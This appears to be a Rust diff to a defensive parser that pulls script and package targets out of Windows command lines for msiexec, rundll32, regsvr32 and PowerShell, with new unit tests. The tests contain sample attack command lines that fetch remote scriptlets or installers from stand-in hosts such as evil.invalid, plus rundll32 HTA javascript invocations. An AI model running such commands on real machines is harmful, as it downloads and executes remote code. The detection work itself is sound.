@@ -186,6 +186,9 @@ pub fn extract_for_processor(processor_or_image: &str, raw_cmdline: &str) -> Vec
         .trim_matches('"')
         .to_ascii_lowercase();
     let stem = base.strip_suffix(".exe").unwrap_or(&base);
+    if PowerShellEdition::from_image(processor_or_image).is_some() {
+        return extract_for_kind(&ArgExtractorKind::PowerShell, raw_cmdline);
+    }
     let kind = match stem {
         "powershell" | "powershell_ise" | "pwsh" => ArgExtractorKind::PowerShell,
         "wscript" | "cscript" => ArgExtractorKind::Wsh,
@@ -562,19 +565,77 @@ fn extract_msiexec(raw_cmdline: &str) -> Vec<ExtractedTarget> {
         if let Some(action) = action_hint
             && let Some(pkg) = args.get(i + 1)
         {
-            let target = if is_remote_url(pkg) {
-                ExtractedTarget::url(pkg, Some(ScriptTypeId::WINDOWS_INSTALLER)).with_action(action)
-            } else {
-                ExtractedTarget::file(pkg, Some(ScriptTypeId::WINDOWS_INSTALLER))
-                    .with_action(action)
-            };
-            out.push(target);
+            push_msi_target(&mut out, pkg, action);
             i += 2;
+            continue;
+        }
+        // Space-less attached form (e.g. `/ihttp://...`, `/i"C:\a.msi"`, `-i...`, `\u{2013}i...`).
+        if let Some((action, attached)) = extract_msiexec_attached(&norm) {
+            push_msi_target(&mut out, attached, action);
+            i += 1;
             continue;
         }
         i += 1;
     }
     out
+}
+
+fn push_msi_target(out: &mut Vec<ExtractedTarget>, raw_pkg: &str, action: &str) {
+    let pkg = raw_pkg.trim().trim_matches('"');
+    if pkg.is_empty() {
+        return;
+    }
+    let target = if is_remote_url(pkg) {
+        ExtractedTarget::url(pkg, Some(ScriptTypeId::WINDOWS_INSTALLER)).with_action(action)
+    } else {
+        ExtractedTarget::file(pkg, Some(ScriptTypeId::WINDOWS_INSTALLER)).with_action(action)
+    };
+    out.push(target);
+}
+
+fn extract_msiexec_attached(norm: &str) -> Option<(&'static str, &str)> {
+    let rest = norm.strip_prefix('/').or_else(|| norm.strip_prefix('-'))?;
+    if rest.len() < 2 {
+        return None;
+    }
+    let rest_lower = rest.to_ascii_lowercase();
+    // `/i` has no other `msiexec` switches sharing the `i` prefix, so any
+    // non-empty attached suffix is the package URL/path.
+    if rest_lower.starts_with('i') {
+        let pkg = rest[1..].trim_matches('"');
+        return (!pkg.is_empty()).then_some(("msi_install", pkg));
+    }
+    // For `/jm`, `/ju`, `/a`, `/j`, `/p`, `/x`, avoid false positives on
+    // switches such as `/passive` or `/promptrestart` by requiring the attached
+    // suffix to look like a URL, path, package file, or product GUID.
+    let (prefix_len, action) = if rest_lower.starts_with("jm") || rest_lower.starts_with("ju") {
+        (2, "msi_advertise")
+    } else if rest_lower.starts_with('a') {
+        (1, "msi_admin_install")
+    } else if rest_lower.starts_with('j') {
+        (1, "msi_advertise")
+    } else if rest_lower.starts_with('p') {
+        (1, "msi_patch")
+    } else if rest_lower.starts_with('x') {
+        (1, "msi_uninstall")
+    } else {
+        return None;
+    };
+    let pkg = rest.get(prefix_len..)?.trim_matches('"');
+    if pkg.is_empty() {
+        return None;
+    }
+    if is_remote_url(pkg)
+        || is_unc_path(pkg)
+        || pkg.contains('\\')
+        || pkg.contains('/')
+        || looks_like_script_ext(pkg, &["msi", "msp"])
+        || pkg.starts_with('{')
+    {
+        Some((action, pkg))
+    } else {
+        None
+    }
 }
 
 fn extract_wusa(raw_cmdline: &str) -> Vec<ExtractedTarget> {
@@ -695,18 +756,11 @@ fn extract_rundll32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
         return out;
     }
 
-    // `rundll32 shell32.dll,Control_RunDLL <file>.cpl[,...]`
-    if lower_first.contains("control_rundll")
-        || args
-            .get(2)
-            .is_some_and(|a| a.to_ascii_lowercase().starts_with("control_rundll"))
-    {
-        let idx = if lower_first.contains("control_rundll") {
-            2
-        } else {
-            3
-        };
-        if let Some(cpl_arg) = args.get(idx) {
+    let (dll_part, entry_lower, rest_start) = parse_rundll32_entry(&args);
+
+    // `rundll32 shell32.dll,Control_RunDLL <file>.cpl[,...]` (including comma+space variants)
+    if entry_lower.starts_with("control_rundll") {
+        if let Some(cpl_arg) = args.get(rest_start) {
             let cpl_path = cpl_arg.split(',').next().unwrap_or(cpl_arg);
             out.push(ExtractedTarget::file(
                 cpl_path,
@@ -716,9 +770,9 @@ fn extract_rundll32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
         return out;
     }
 
-    // `rundll32 mshtml.dll,RunHTMLApplication ...`
-    if lower_first.contains("runhtmlapplication") {
-        let rest = args[2..].join(" ");
+    // `rundll32 mshtml.dll,RunHTMLApplication ...` (including comma+space variants)
+    if entry_lower.starts_with("runhtmlapplication") {
+        let rest = args.get(rest_start..).unwrap_or_default().join(" ");
         if !rest.is_empty() {
             out.push(
                 ExtractedTarget::protocol(&rest, Some(ScriptTypeId::HTML_APPLICATION))
@@ -729,10 +783,12 @@ fn extract_rundll32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
     }
 
     // `rundll32 setupapi.dll,InstallHinfSection DefaultInstall 132 <file>.inf`
-    if lower_first.contains("installhinfsection") || lower_first.contains("launchinfsection") {
+    if entry_lower.starts_with("installhinfsection") || entry_lower.starts_with("launchinfsection")
+    {
         if let Some(inf) = args
+            .get(rest_start..)
+            .unwrap_or_default()
             .iter()
-            .skip(2)
             .find(|a| looks_like_script_ext(a, &["inf"]))
         {
             out.push(ExtractedTarget::file(inf, Some(ScriptTypeId::INF)));
@@ -741,7 +797,6 @@ fn extract_rundll32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
     }
 
     // `rundll32 <file>.cpl,CPlApplet`
-    let dll_part = first.split(',').next().unwrap_or(first);
     if looks_like_script_ext(dll_part, &["cpl"]) {
         out.push(ExtractedTarget::file(
             dll_part,
@@ -749,6 +804,43 @@ fn extract_rundll32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
         ));
     }
     out
+}
+
+/// Parses `rundll32 <dll>[,| ]<entry> [rest...]` across `dll,Entry`,
+/// `dll, Entry`, `dll , Entry`, `dll ,Entry`, `dll Entry`, and quoted
+/// `"dll, Entry"` forms, returning `(dll, entry_lowercase, rest_start_idx)`.
+fn parse_rundll32_entry(args: &[String]) -> (&str, String, usize) {
+    let first = &args[1];
+    if let Some((dll, after_comma)) = first.split_once(',') {
+        let inline_entry = after_comma.trim().trim_start_matches(',').trim();
+        if !inline_entry.is_empty() {
+            return (dll.trim(), inline_entry.to_ascii_lowercase(), 2);
+        }
+        let mut idx = 2usize;
+        while args
+            .get(idx)
+            .is_some_and(|a| a.trim().chars().all(|c| c == ','))
+        {
+            idx += 1;
+        }
+        let entry = args
+            .get(idx)
+            .map(|a| a.trim().trim_start_matches(',').trim().to_ascii_lowercase())
+            .unwrap_or_default();
+        return (dll.trim(), entry, idx.saturating_add(1));
+    }
+    let mut idx = 2usize;
+    while args
+        .get(idx)
+        .is_some_and(|a| a.trim().chars().all(|c| c == ','))
+    {
+        idx += 1;
+    }
+    let entry = args
+        .get(idx)
+        .map(|a| a.trim().trim_start_matches(',').trim().to_ascii_lowercase())
+        .unwrap_or_default();
+    (first.trim(), entry, idx.saturating_add(1))
 }
 
 fn extract_regsvr32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
@@ -761,9 +853,10 @@ fn extract_regsvr32(raw_cmdline: &str) -> Vec<ExtractedTarget> {
             .strip_prefix("/i:")
             .or_else(|| lower.strip_prefix("-i:"))
         {
-            // Keep original case for URL/path.
-            let orig_val = &tok[3..];
-            if !val.is_empty() {
+            // Slice the dash-normalized token (not raw `tok`) so multi-byte
+            // Unicode dashes such as `\u{2013}` do not shift the prefix offset.
+            let orig_val = norm[3..].trim_matches('"');
+            if !val.is_empty() && !orig_val.is_empty() {
                 if is_remote_url(orig_val) {
                     out.push(
                         ExtractedTarget::url(
@@ -2532,6 +2625,183 @@ mod tests {
         assert_eq!(
             shebang,
             Some(("/usr/bin/env".to_owned(), Some("bash".to_owned())))
+        );
+    }
+
+    #[test]
+    fn regsvr32_unicode_dashes_extract_remote_url_without_corrupting_prefix() {
+        let en_dash = extract_for_processor(
+            "regsvr32",
+            "regsvr32 /s /n /u \u{2013}i:http://evil.invalid/a.sct scrobj.dll",
+        );
+        assert_eq!(en_dash.len(), 1);
+        assert_eq!(en_dash[0].kind, TargetKind::Url);
+        assert!(en_dash[0].is_remote);
+        assert_eq!(en_dash[0].raw, "http://evil.invalid/a.sct");
+        assert_eq!(
+            en_dash[0].action_hint.as_deref(),
+            Some("regsvr32_remote_scriptlet")
+        );
+
+        let em_dash = extract_for_processor(
+            "regsvr32",
+            "regsvr32 /s /u \u{2014}I:HTTPS://Evil.Invalid/Case.sct scrobj.dll",
+        );
+        assert_eq!(em_dash.len(), 1);
+        assert_eq!(em_dash[0].kind, TargetKind::Url);
+        assert!(em_dash[0].is_remote);
+        assert_eq!(em_dash[0].raw, "HTTPS://Evil.Invalid/Case.sct");
+
+        let local = extract_for_processor(
+            "regsvr32",
+            "regsvr32 /s /u \u{2212}i:C:\\Temp\\local.sct scrobj.dll",
+        );
+        assert_eq!(local.len(), 1);
+        assert_eq!(local[0].kind, TargetKind::File);
+        assert!(!local[0].is_remote);
+        assert_eq!(
+            local[0].normalized_path.as_deref(),
+            Some(r"C:\Temp\local.sct")
+        );
+
+        // Empty `/i:` produces no target.
+        assert!(extract_for_processor("regsvr32", "regsvr32 /s /i: scrobj.dll").is_empty());
+    }
+
+    #[test]
+    fn msiexec_spaceless_flags_and_unicode_dashes_extract_without_false_positives() {
+        let url_slash = extract_for_processor(
+            "msiexec",
+            r#"msiexec.exe /ihttp://evil.invalid/pkg.msi /qn"#,
+        );
+        assert_eq!(url_slash.len(), 1);
+        assert_eq!(url_slash[0].kind, TargetKind::Url);
+        assert!(url_slash[0].is_remote);
+        assert_eq!(url_slash[0].raw, "http://evil.invalid/pkg.msi");
+        assert_eq!(url_slash[0].action_hint.as_deref(), Some("msi_install"));
+
+        let quoted_path = extract_for_processor(
+            "msiexec",
+            r#"msiexec.exe /i"C:\My Installs\suite.msi" /passive /promptrestart"#,
+        );
+        assert_eq!(
+            quoted_path.len(),
+            1,
+            "must not treat /passive or /promptrestart as /p"
+        );
+        assert_eq!(quoted_path[0].kind, TargetKind::File);
+        assert_eq!(
+            quoted_path[0].normalized_path.as_deref(),
+            Some(r"C:\My Installs\suite.msi")
+        );
+
+        let unicode_dash = extract_for_processor(
+            "msiexec",
+            "msiexec \u{2013}ihttps://cdn.example/drop.msi /quiet",
+        );
+        assert_eq!(unicode_dash.len(), 1);
+        assert_eq!(unicode_dash[0].kind, TargetKind::Url);
+        assert_eq!(unicode_dash[0].raw, "https://cdn.example/drop.msi");
+
+        let dash_quoted =
+            extract_for_processor("msiexec", "msiexec \u{2014}i\"C:\\Temp\\evil.msi\"");
+        assert_eq!(dash_quoted.len(), 1);
+        assert_eq!(
+            dash_quoted[0].normalized_path.as_deref(),
+            Some(r"C:\Temp\evil.msi")
+        );
+
+        let patch_url = extract_for_processor("msiexec", r#"msiexec /phttp://evil.invalid/p.msp"#);
+        assert_eq!(patch_url.len(), 1);
+        assert_eq!(patch_url[0].kind, TargetKind::Url);
+        assert_eq!(patch_url[0].action_hint.as_deref(), Some("msi_patch"));
+
+        let admin_unc = extract_for_processor("msiexec", r#"msiexec /a\\srv\sw\admin.msi"#);
+        assert_eq!(admin_unc.len(), 1);
+        assert!(admin_unc[0].is_remote);
+        assert_eq!(
+            admin_unc[0].action_hint.as_deref(),
+            Some("msi_admin_install")
+        );
+
+        let adv = extract_for_processor("msiexec", r#"msiexec /jmC:\pkg\adv.msi"#);
+        assert_eq!(adv.len(), 1);
+        assert_eq!(adv[0].action_hint.as_deref(), Some("msi_advertise"));
+
+        let adv_single = extract_for_processor("msiexec", r#"msiexec /jC:\pkg\adv2.msi"#);
+        assert_eq!(adv_single.len(), 1);
+        assert_eq!(adv_single[0].action_hint.as_deref(), Some("msi_advertise"));
+
+        let uninstall_guid = extract_for_processor(
+            "msiexec",
+            r#"msiexec /x{11111111-2222-3333-4444-555555555555}"#,
+        );
+        assert_eq!(uninstall_guid.len(), 1);
+        assert_eq!(
+            uninstall_guid[0].action_hint.as_deref(),
+            Some("msi_uninstall")
+        );
+    }
+
+    #[test]
+    fn rundll32_handles_comma_space_and_space_separated_entrypoints() {
+        for cmd in [
+            r#"rundll32.exe mshtml.dll, RunHTMLApplication javascript:alert(1)"#,
+            r#"rundll32.exe mshtml.dll , RunHTMLApplication javascript:alert(1)"#,
+            r#"rundll32.exe mshtml.dll ,RunHTMLApplication javascript:alert(1)"#,
+            r#"rundll32.exe mshtml.dll RunHTMLApplication javascript:alert(1)"#,
+            r#"rundll32.exe "mshtml.dll, RunHTMLApplication" javascript:alert(1)"#,
+        ] {
+            let targets = extract_for_processor("rundll32", cmd);
+            assert_eq!(targets.len(), 1, "expected 1 target for `{cmd}`");
+            assert_eq!(targets[0].kind, TargetKind::ProtocolScript);
+            assert_eq!(targets[0].raw, "javascript:alert(1)");
+            assert_eq!(targets[0].action_hint.as_deref(), Some("rundll32_run_hta"));
+        }
+
+        for cmd in [
+            r#"rundll32.exe shell32.dll, Control_RunDLL C:\Temp\applet.cpl"#,
+            r#"rundll32.exe shell32.dll , Control_RunDLL C:\Temp\applet.cpl,@0"#,
+            r#"rundll32.exe shell32.dll Control_RunDLL C:\Temp\applet.cpl"#,
+        ] {
+            let targets = extract_for_processor("rundll32", cmd);
+            assert_eq!(targets.len(), 1, "expected 1 target for `{cmd}`");
+            assert_eq!(targets[0].kind, TargetKind::File);
+            assert_eq!(
+                targets[0].normalized_path.as_deref(),
+                Some(r"C:\Temp\applet.cpl")
+            );
+        }
+
+        for cmd in [
+            r#"rundll32.exe setupapi.dll, InstallHinfSection DefaultInstall 132 C:\Temp\x.inf"#,
+            r#"rundll32.exe advpack.dll, LaunchINFSection C:\Temp\x.inf"#,
+        ] {
+            let targets = extract_for_processor("rundll32", cmd);
+            assert_eq!(targets.len(), 1, "expected 1 target for `{cmd}`");
+            assert_eq!(targets[0].kind, TargetKind::File);
+            assert_eq!(
+                targets[0].normalized_path.as_deref(),
+                Some(r"C:\Temp\x.inf")
+            );
+        }
+
+        let cpl_space =
+            extract_for_processor("rundll32", r#"rundll32 C:\Temp\custom.cpl, CPlApplet"#);
+        assert_eq!(cpl_space.len(), 1);
+        assert_eq!(
+            cpl_space[0].normalized_path.as_deref(),
+            Some(r"C:\Temp\custom.cpl")
+        );
+
+        // 8.3 PowerShell short-name dispatch in `extract_for_processor`.
+        let ps_short =
+            extract_for_processor("POWERS~1.EXE", r#"POWERS~1.EXE -f C:\Scripts\run.ps1"#);
+        assert_eq!(ps_short.len(), 1);
+        assert_eq!(ps_short[0].kind, TargetKind::File);
+        assert_eq!(
+            ps_short[0].normalized_path.as_deref(),
+            Some(r"C:\Scripts\run.ps1")
         );
     }
 }
